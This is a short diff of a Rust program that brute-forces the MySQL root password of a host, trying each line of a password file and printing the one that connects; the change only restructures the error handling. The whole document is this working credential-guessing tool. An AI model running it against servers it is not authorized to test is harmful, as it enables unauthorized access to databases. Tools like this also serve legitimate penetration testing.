@@ -11,14 +11,11 @@ fn main() {
     let passwords = fs::read_to_string(&args[2]).unwrap();
     for password in passwords.lines() {
         let url = format!("mysql://root:{}@{}/mysql", password, args[1]);
-        match Pool::new(url.as_str()) {
-            Ok(pool) => {
-                if pool.get_conn().is_ok() {
-                    println!("[+] Mot de passe trouvé: {password}");
-                    return;
-                }
+        if let Ok(pool) = Pool::new(url.as_str()) {
+            if pool.get_conn().is_ok() {
+                println!("[+] Mot de passe trouvé: {password}");
+                return;
             }
-            Err(_) => {}
         }
     }
     println!("[-] Mot de passe non trouvé");
